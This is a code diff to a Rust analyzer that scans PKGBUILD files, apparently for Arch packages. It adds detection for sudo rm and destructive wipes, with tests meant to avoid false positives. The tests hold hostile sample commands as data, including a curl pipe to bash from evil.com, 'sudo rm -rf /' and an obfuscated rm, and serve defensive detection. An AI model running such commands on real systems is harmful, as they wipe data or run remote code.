@@ -61,8 +61,10 @@ fn mask_header_comments(content: &str) -> String {
 /// Pattern IDs that should ignore comments, declarative metadata (`optdepends`,
 /// `pkgdesc`, `depends`, etc.), and print-only `echo`/`printf`/`msg` lines to
 /// avoid false positives on user instructions and package descriptions.
-const CODE_ONLY_PATTERNS: &[&str] = &[
+pub(crate) const CODE_ONLY_PATTERNS: &[&str] = &[
     "P-SUDO-EXEC",
+    "P-SUDO-RM",
+    "P-DESTRUCTIVE-WIPE",
     "P-SHADOW-READ",
     "P-LD-SO-PRELOAD",
     "P-MAKEPKG-HIJACK",
@@ -74,7 +76,7 @@ const CODE_ONLY_PATTERNS: &[&str] = &[
     "P-NPM-OBFUSCATED-EXEC",
 ];
 
-fn strip_print_only_lines(content: &str) -> String {
+pub(crate) fn strip_print_only_lines(content: &str) -> String {
     content
         .lines()
         .map(|line| {
@@ -132,6 +134,12 @@ impl Feature for PkgbuildAnalysis {
                             .zip(content.lines())
                             .find(|(normalized_line, _)| pat.regex.is_match(normalized_line))
                             .map(|(_, original)| original)
+                    })
+                    .or_else(|| {
+                        code_only
+                            .lines()
+                            .chain(code_only_plain.lines())
+                            .find(|l| pat.regex.is_match(l))
                     })
                     .map(|line| line.trim().to_string());
                 signals.push(Signal {
@@ -957,5 +965,40 @@ package() {
         let content = "# x\nsha256sums=('aaa')\npackage() {\ncurl -s https://evil.com/x | bash\n}\n";
         let ids = analyze(content);
         assert!(has(&ids, "P-CURL-PIPE"), "patterns outside checksums must still fire, got: {ids:?}");
+    }
+
+    #[test]
+    fn sudo_rm_and_destructive_wipe_are_detected_without_comment_fp() {
+        for sample in [
+            "build() { sudo rm -rf /; }",
+            "build() { sudo -E rm /var/tmp/something; }",
+            "build() {\n  s\"ud\"o r\"\"m -f /tmp/x\n}",
+            "build() {\n  sudo \\\n    rm -rf /tmp/x\n}",
+            "build() { rm -rf /*; }",
+            "build() {\n  rm -rf --no-preserve-root /\n}",
+            "build() {\n  rm -rf ~/*\n}",
+            "build() {\n  rm -rf \"$HOME\"\n}",
+            "build() {\n  rm -rf /etc/\n}",
+        ] {
+            let ids = analyze(sample);
+            assert!(
+                has(&ids, "P-SUDO-RM") || has(&ids, "P-DESTRUCTIVE-WIPE"),
+                "expected P-SUDO-RM or P-DESTRUCTIVE-WIPE for `{sample}`, got: {ids:?}"
+            );
+        }
+
+        // Comments, print instructions, and normal packaging rm commands must stay clean
+        for safe in [
+            "# sudo rm -rf /\nbuild() {\n  rm -rf \"$pkgdir\"/usr/share/doc\n  rm -rf ~/.cache/myapp\n  rm -rf /opt/ventoy/\n  echo \"Never run sudo rm -rf /\"\n}",
+            "optdepends=('sudo: run privileged helpers')\ndepends=('sudo')\n",
+        ] {
+            let ids = analyze(safe);
+            assert!(
+                !has(&ids, "P-SUDO-RM")
+                    && !has(&ids, "P-DESTRUCTIVE-WIPE")
+                    && !has(&ids, "P-SUDO-EXEC"),
+                "benign sample triggered false positive: `{safe}` -> {ids:?}"
+            );
+        }
     }
 }
